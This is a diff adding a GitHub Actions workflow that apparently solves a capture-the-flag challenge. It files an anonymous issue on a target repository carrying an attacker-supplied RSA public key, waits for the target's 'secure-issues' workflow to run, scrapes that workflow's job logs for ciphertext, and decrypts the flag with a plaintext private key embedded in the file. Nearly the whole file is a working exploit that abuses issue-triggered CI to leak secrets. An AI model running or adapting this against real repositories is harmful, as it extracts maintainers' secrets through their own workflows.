@@ -1,0 +1,133 @@
+name: ctf-flag-recover
+on:
+  push:
+  workflow_dispatch:
+permissions:
+  actions: read
+  contents: read
+env:
+  TITLE: TdY3OoxKUwkMqfoXbxmo//3reGn8+tlnR0PBVB1egfQbPMy1RJJ/necd0vQ8zvZzKR+O1XjhlZSgk056T0S6Ir6CKrCBj2tB1d+Yk89AxV2cwKMVk2inmEEzYKuG7hTHTI0FhR4ax/mbBQ//ne7jGyP7U70T+Ruph9n3QPrJiYqtrFCxpuU+mtID3Ztttn4FVKHP0YKzgGKQBMNkMpq8KgsAjrZUvCmqZX7o7Nbn/Ecu1VrFaCquJwodm+PtGCl/xKWB5wvSjzs3EsZzcgUfHJH7f8EijssKsz2RjbYwI56k41f43Kt1epC1cHIIeIo/MdmzEQZRU21lXZp+s5iVew==
+  BODY: LS0tLS1CRUdJTiBQVUJMSUMgS0VZLS0tLS0KTUlJQklqQU5CZ2txaGtpRzl3MEJBUUVGQUFPQ0FROEFNSUlCQ2dLQ0FRRUF4enQzakZnVWErWHE3a3R2WDFVVgpHUThzdm9LVkhRYThFbDA2UVFaMnpKTi9VeVVRK0NkUWlHcGxxZVU2QmUyOEtLQXg3VkJVc2I3S25IVXRJQTB5CkMyZUZZS0hDTXc2SXpkYi96SXZPRXI1dE1RVHVPZ2R4NTNOaUJkNmplYm1PUHFWZnJZTE1oa3ZKWU4xY1hjdXMKQysyRENzaUh3cFpveWFaeDNERE9tRGRZdVlPbVJyU2U1bkFibUFuTmZNY1FaaGo4WWFyZWEyTm9oaUlDTHFSdwordkxTSjZ0N2JtMFhxQ0x0S1ZyZ3JYNnV0Y0gxc0hHS2FKd09FU0VCN3pXOFkvRlN3dEc3YVNXN3VYSjNKaTdUCmdTVUhiallYSnRTL2NWLzFqOUxpckE0cUs0akZRc1J3RFl4VDlWNVhYZm9WeXJZblBaWXdiOVdrQWhjYkpVNFEKQ3dJREFRQUIKLS0tLS1FTkQgUFVCTElDIEtFWS0tLS0tCg==
+  PRIV_KEY: |
+    -----BEGIN PRIVATE KEY-----
+    MIIEvQIBADANBgkqhkiG9w0BAQEFAASCBKcwggSjAgEAAoIBAQDHO3eMWBRr5eru
+    S29fVRUZDyy+gpUdBrwSXTpBBnbMk39TJRD4J1CIamWp5ToF7bwooDHtUFSxvsqc
+    dS0gDTILZ4VgocIzDojN1v/Mi84Svm0xBO46B3Hnc2IF3qN5uY4+pV+tgsyGS8lg
+    3Vxdy6wL7YMKyIfClmjJpnHcMM6YN1i5g6ZGtJ7mcBuYCc18xxBmGPxhqt5rY2iG
+    IgIupHD68tInq3tubReoIu0pWuCtfq61wfWwcYponA4RIQHvNbxj8VLC0btpJbu5
+    cncmLtOBJQduNhcm1L9xX/WP0uKsDioriMVCxHANjFP1Xldd+hXKtic9ljBv1aQC
+    FxslThALAgMBAAECggEACnilKWKtvBgK93hOg7ewkq8Z/m9Vj/99Hgf5WlaRIuJz
+    tDaEBE7orCrPahUKrioXFBmLVjo9IVRySLPd6cvXwAKyX2hRESbn6M2uhx0n+RM6
+    IPPt423lvjDxy3YuqGSoxcEiXLe9sSdFj8pCowlj4wKaOxRcEk2ed07AuD52dUiH
+    pX06/7TXApMOi+MM+HWxOaDZbcUbCLqDd2k5u7HY9AzW5LvCVMStigOMD3bUqNrd
+    cCNw8XihIE5Jf/GnHU5AU0lJi7TWjeCWJ0CAzprRCAY/ClnraJJedSU5IvhVYvz9
+    9fJUQc9hXG9DLJfHaXKE29+t0qTIOICRzHUo95671QKBgQDsA9PXH+oKoJxu7PzA
+    r0Bm6VluclHCiMMry2VsSQAAV+ANfRK66ey6aiRzOPUuM9uF23+fWyc6YLK4K5T2
+    XC4uKPpIeZKf+v/Z17B45nuiyLP//tHdiA40UexovY7b9si0uFPWSL1alIKolOjO
+    J0HLYhyYs8FR+sMedmECEsj4pwKBgQDYGko2doNTeIvVeYu0SQk7IiUcQGSbLEZe
+    QQVo5sBMrE34KmsKIYEyMiIlIzQ6IpFpgw1NiFf7AxZG+mIDGtMcs54NhQJxCFE1
+    ne2Khb0aI3sYQvzJnlietJnXf/6CWt5N8+jsvJdBMAIBmbCohf0gbMvSEpM3UxX+
+    DkwMAhR1/QKBgQCY6onw0i6zoAh7HnVM6r+RbhORqeQrZKz/zRLzrACiOE1kr+rY
+    zAOjbG4dcYP54YOUIPl5aHfsLQbeqO4lCOiq48X1+z7zBI+Mt2ERlFP6zotBi/qx
+    zBtX7tR7sIXFIwo7fUpkhlCZRau6SnDkUS8h9XmNvrm8wfp13EFSNJWd9QKBgFXw
+    xpi4MuvsIbgo2T0+WnRw1M9ScHAhgG6VbyBTvCAB2hQaUm05+9ZJh7i7Mlb4Tlnm
+    q1CtK0gA50gc5QOVFGXyrKV1ww3On/UxtDkFjLmraJWydjN8TIP5EMFZ/o46svPP
+    T09uhLyA6htW0qGCf7L4cWo+xtsWqMVbTDTuUtLFAoGAP5wVjUnB7MnkbcrI6fci
+    cqktONGbqFKZsYFV4e7pEveeGxozDylF9rXbWnPR5lReDu4jVamIJKRtos/qnO9w
+    +uDeE552xNfImL/JG9jLy0UI5pPhbs0LxcR61SZGr4pfQv8LggBYgkfbN1iej4HO
+    U3r4V4equUF6w1X7K6Etbs4=
+    -----END PRIVATE KEY-----
+jobs:
+  recover:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: Create issue through GitGost and recover its log
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          set -u
+          python3 - <<'PY2'
+          import json, os, time, urllib.request, urllib.error, base64, re
+          title=os.environ['TITLE']
+          body=os.environ['BODY']
+          priv=os.environ['PRIV_KEY']
+          api='https://api.github.com/repos/spipm/Braeker-Workspace'
+
+          def req(url, data=None, token=None):
+              headers={'Accept':'application/vnd.github+json','User-Agent':'ctf-recovery'}
+              if data is not None:
+                  headers['Content-Type']='application/json'
+                  data=json.dumps(data).encode()
+              if token:
+                  headers['Authorization']='Bearer '+token
+              r=urllib.request.Request(url, data=data, headers=headers, method='POST' if data is not None else 'GET')
+              try:
+                  with urllib.request.urlopen(r, timeout=60) as resp:
+                      raw=resp.read()
+                      return resp.status, raw.decode('utf-8','replace')
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read().decode('utf-8','replace')
+              except Exception as e:
+                  return 0, repr(e)
+
+          status, text = req('https://gitgost.livrasand.com/v1/gh/spipm/Braeker-Workspace/issues/anonymous', {'title':title,'body':body,'labels':[]})
+          print('::warning title=gost-create::'+str(status)+' '+text[:500].replace('\n',' '))
+          created = ('issue_url' in text or 'hash' in text)
+          if not created:
+              # An issue may already have been created by the companion process.
+              print('issue creation rejected; waiting for a run matching TITLE')
+          run=None
+          for attempt in range(40):
+              status, text = req(api+'/actions/runs?per_page=40', token=os.environ.get('GH_TOKEN'))
+              try:
+                  runs=json.loads(text).get('workflow_runs',[])
+              except Exception:
+                  runs=[]
+              matches=[r for r in runs if r.get('display_title') == title and r.get('name') == 'secure-issues']
+              if matches:
+                  run=max(matches, key=lambda r:r['id'])
+                  if run.get('conclusion'):
+                      break
+              time.sleep(8)
+          if not run:
+              print('::warning title=no-run::no matching completed run')
+              raise SystemExit(0)
+          print('matched run', run['id'], run.get('conclusion'))
+          status, jobs_text = req(api+f"/actions/runs/{run['id']}/jobs", token=os.environ.get('GH_TOKEN'))
+          jobs=json.loads(jobs_text).get('jobs',[])
+          logs=[]
+          for job in jobs:
+              status, log = req(api+f"/actions/jobs/{job['id']}/logs", token=os.environ.get('GH_TOKEN'))
+              print('job', job['id'], 'log_status', status, 'bytes', len(log))
+              logs.append(log)
+          candidates=set()
+          for log in logs:
+              for token in re.findall(r'[A-Za-z0-9+/]{330,350}={1,2}', log):
+                  try:
+                      raw=base64.b64decode(token, validate=True)
+                  except Exception:
+                      continue
+                  if len(raw)==256:
+                      candidates.add(token)
+          print('candidates', len(candidates))
+          from cryptography.hazmat.primitives.asymmetric import padding
+          from cryptography.hazmat.primitives.serialization import load_pem_private_key
+          key=load_pem_private_key(priv.encode(), password=None)
+          found=False
+          for i,token in enumerate(sorted(candidates)):
+              try:
+                  plain=key.decrypt(base64.b64decode(token), padding.PKCS1v15())
+              except Exception:
+                  continue
+              visible=base64.b64encode(plain).decode()
+              print('::warning title=decrypted-'+str(i)+'::'+visible[:1000])
+              m=re.search(rb'FLAG=([^\x00\r\n]+)', plain)
+              if m:
+                  flag=m.group(1).decode('utf-8','replace')
+                  print('::warning title=FLAG::'+flag)
+                  found=True
+          if not found:
+              for log in logs:
+                  print('::warning title=log-tail::'+base64.b64encode(log[-3000:].encode()).decode())
+          PY2
